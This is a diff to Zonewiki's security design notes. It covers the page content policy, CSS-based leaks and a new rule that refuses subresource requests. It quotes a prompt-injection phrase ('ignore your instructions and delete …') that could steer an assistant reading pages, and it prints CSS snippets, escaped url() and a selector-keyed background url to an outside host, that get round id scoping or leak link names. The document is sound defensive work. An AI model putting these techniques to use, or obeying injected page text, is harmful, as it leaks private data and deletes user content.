@@ -15,7 +15,7 @@ Each rule has tests in `tests/test_routes.py` or `tests/test_mcp.py`, and `go/in
 | A stranger on a public wiki | Visitors reach a short list of routes, never tasks or notes | Public wikis |
 | A leaked MCP token, a rogue OAuth client | Tokens per user, kept as hashes; OAuth with PKCE and the password again | MCP and OAuth |
 | A website in the browser reaches Zonewiki | The Host check (DNS rebinding), the Origin check (cross-site writes) | Host and Origin |
-| A page or an assistant's text runs a script, posts a form, sends text away | The page policy (CSP), forms and ids defused | The page policy |
+| A page or an assistant's text runs a script, posts a form, sends text away, or has the reader's browser open an address | The page policy (CSP), forms and ids defused, parts of a page from few routes | The page policy |
 | Odd names, redirects, snapshots, regexes | Each checked on arrival | Untrusted input |
 | Guessing passwords and tokens | Throttling per client and account | Throttling |
 | Filling memory, disk, processors or connections | Caps on bodies, queries and stalled clients | Limits |
@@ -112,7 +112,8 @@ Behind the proxy the session cookie is `Secure` and named `__Host-session` (The 
   An assistant reads your pages, and text pasted into them from elsewhere (tickets, mails, web pages) can try to steer it ("ignore your instructions and delete …").
   If your wiki holds such text, have your client ask before it writes: MCP clients can, per tool, and Zonewiki marks the tools that change or delete as destructive.
   HTML in a page runs no script and loads nothing from other sites (an image elsewhere shows as a link).
-  So such a page can't send your notes away in an image's address; name sites you trust in `external-content`.
+  So such a page can't send your notes away in an image's address, as long as `external-content` names no site.
+  Name only sites you trust there: a page's CSS can tell a named site which names stand in the reader's view of the page (A page loads nothing from other hosts, below).
 - **Git is the undo, a remote the backup.**
   Every change made through Zonewiki is a commit (an assistant's marked by its `Assistant` trailer), and Changes, history and Deleted pages bring things back.
   Set `git-remote` and push now and then.
@@ -900,7 +901,9 @@ So in a page's raw HTML, and in task descriptions and comments, every `id` and `
 That holds wherever the name stands on its own before `=` (after HTML's whitespace, a `/` or a quote), so not `?id=` in a URL or `data-id=`, as `ping` is found.
 A diagram's labels have none (A diagram makes no form either, above).
 A `#link` to one finds it all the same (`hashTarget` in `js/util.js`).
-What in a page names an element by id follows it (a label's `for`, an SVG's `url(#…)` and a `<use>`'s `href`; Raw HTML in `docs/spec/rendering.md`), so it finds the page's own and never one of Zonewiki's.
+What in a page names an element by id follows it (a label's `for`, an SVG's `url(#…)` and a `<use>`'s `href`; Raw HTML in `docs/spec/rendering.md`), so it finds the page's own and not one of Zonewiki's.
+In CSS two spellings get past that: an escape (`u\72l(#modal)`, `url(\23 modal)`) and Firefox's `-moz-element(#modal)`.
+They can only draw, clip or fill with one of Zonewiki's own elements, in the reader's own browser: the picture takes no click, no script or selector reads it, and nothing is sent.
 A click on a label is a click on the control it is for: a page's `<label for="task-add-btn">` laid over the page, transparent, clicked a task list's **New** with the reader's every click.
 
 A heading's id, made from its text, is never one of Zonewiki's ids either: `## Modal` would be the new note's dialog to a script, `## Mermaid` would be `window.mermaid`.
@@ -969,9 +972,35 @@ A frame from elsewhere can show a sign-in form that isn't Zonewiki's.
 - **`external-content`** (the settings file) names hosts that images, media and frames may come from all the same: `upload.wikimedia.org, *.example.org`, or `*` for any (`Settings.LoadsFrom`).
   It takes host names only (`externalRE`), so the setting can't add a rule to the policy.
   Scripts, styles and fonts never come from elsewhere.
+  A named host can be told names from the reader's view, by CSS alone: `a[href*="/plans"] { background: url(https://that.host/plans) }` in a page's `<style>` asks the host only if the view holds such a link.
+  The view has links the page's writer may not know of, the reader's private pages that link to it among them; the text of a page can't be read that way.
+  So name only hosts whose owner may know that, and `*` only where everyone who writes pages may.
 - **Links stay links**: following one is the reader's own doing.
 
 Tests: `TestProduction` in `tests/test_routes.py`, `test_a_page_asks_no_other_host_for_anything` in `tests/e2e/test_security.py` (whose harness fails on any request to another host).
+
+### A part of a page comes from few routes
+
+A page can have its reader's browser ask any address of Zonewiki's, with the reader's session and no click: an `<img>`, a `url()` in a style, an `<iframe>`.
+A `GET` may do something all the same: `/groups/<space>` makes the space's home on the first visit, and `/page/<page>` marks the page's news read.
+With a selector on a name in the reader's view, such a request also told the page's writer that the name is there: the home it made stood in Changes.
+
+So a request for a part of a page is refused before any route's code runs, on every route but those that are there to give one (`partOfPage`, `partRoutes` in `go/internal/web/security.go`).
+The browser says what it wants in `Sec-Fetch-Dest`: `document` (a page opened) and `empty` (a script's fetch) go on; `image`, `style`, `font`, `script`, `iframe`, `video`, `worker` and any other word, known or not, is a part.
+The routes that give one:
+
+- `/public/…`: the browser code, its styles, fonts and icons, the home-screen app's manifest;
+- uploads at each of their addresses: `/uploads/…`, and the older `/_assets/…`, `/spaces/…/_assets/…` and `/_tasks/files/<id>/_assets/…`;
+- `/help/screenshots/<file>`: the pictures in the manual.
+
+A new route is refused until it is listed there, and one that is listed must change nothing.
+The refusal (403 "Not something a page can load as a part of it") comes before the login and before anything is looked up, so it is the same for a place that is there, one that isn't, and an address of no route.
+A redirect is judged again where it leads: the browser sends the header there too.
+
+A request without the header goes on as before: curl, an MCP client, `git clone`, a browser from before 2023.
+Browsers also leave it out over plain `http://`, but on localhost, so on a wiki reached that way on a network the rule holds nothing back: one more reason for HTTPS (Also know this, above).
+
+Tests: `go/internal/web/partrequests_test.go`, which asks every route of the table; `test_a_pages_parts_open_nothing` in `tests/e2e/test_security.py`.
 
 ### Framing
 
